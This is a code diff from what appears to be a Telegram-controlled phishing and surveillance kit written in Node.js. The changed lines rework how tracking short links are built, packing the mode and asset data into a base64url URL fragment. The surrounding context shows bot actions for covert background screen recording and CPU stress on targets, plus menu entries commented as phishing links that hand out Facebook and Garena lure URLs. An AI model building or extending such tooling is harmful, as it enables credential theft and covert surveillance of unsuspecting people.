@@ -11,7 +11,15 @@ const session = {};
 function genToken() {
   return 't_' + Math.random().toString(36).substring(2, 8) + Date.now().toString(36).slice(-4);
 }
-function b64url(str) { return Buffer.from(str, 'utf8').toString('base64url'); }
+function genCode(n = 6) {
+  const abc = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+  let s = '';
+  for (let i = 0; i < n; i++) s += abc[Math.floor(Math.random() * abc.length)];
+  return s;
+}
+function encPayload(obj) {
+  return Buffer.from(JSON.stringify(obj), 'utf8').toString('base64url');
+}
 
 // ─────────────── ASSETS ───────────────
 const assets = { photo: [], video: [], social: [] };
@@ -32,27 +40,20 @@ function saveAssets() {
 
 // ─────────────── SHORT-LINK STORE ───────────────
 const shortStore = globalThis.__SHORT_STORE || (globalThis.__SHORT_STORE = new Map());
-function genCode(n = 6) {
-  const abc = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
-  let s = '';
-  for (let i = 0; i < n; i++) s += abc[Math.floor(Math.random() * abc.length)];
-  return s;
-}
 
 function buildShortUrl(token, mode, asset = null) {
-  const c1 = genCode(6);
-  shortStore.set(c1, { mode, asset: null, token, ts: Date.now() });
-
-  let c2 = null;
+  const payload = { m: mode };
   if (asset) {
-    c2 = genCode(5);
-    shortStore.set(c2, { mode: 'asset', asset, token, ts: Date.now() });
+    payload.a = { t: asset.type, u: asset.url };
+    if (asset.platform) payload.a.p = asset.platform;
   }
-
+  const enc = encPayload(payload);
   const t = token.length > 8 ? token.slice(0, 8) : token;
-  let url = `${DOMAIN}/r/${c1}?t=${t}`;
-  if (c2) url += `&k=${c2}`;
-  return url;
+
+  const code = genCode(6);
+  shortStore.set(code, { mode, asset, token, ts: Date.now() });
+
+  return `${DOMAIN}/r/${code}?t=${t}#${enc}`;
 }
 
 function buildLinkVariants(token, mode) {
@@ -208,7 +209,7 @@ bot.on('callback_query', async (ctx) => {
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // 🔥 Phishing links — /v/xxxx
+  // Phishing — random /v/xxxx
   if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/8k2m\``, { parse_mode: 'Markdown' });
   if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/3x9q\``, { parse_mode: 'Markdown' });
   if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/v/7t4v\``, { parse_mode: 'Markdown' });
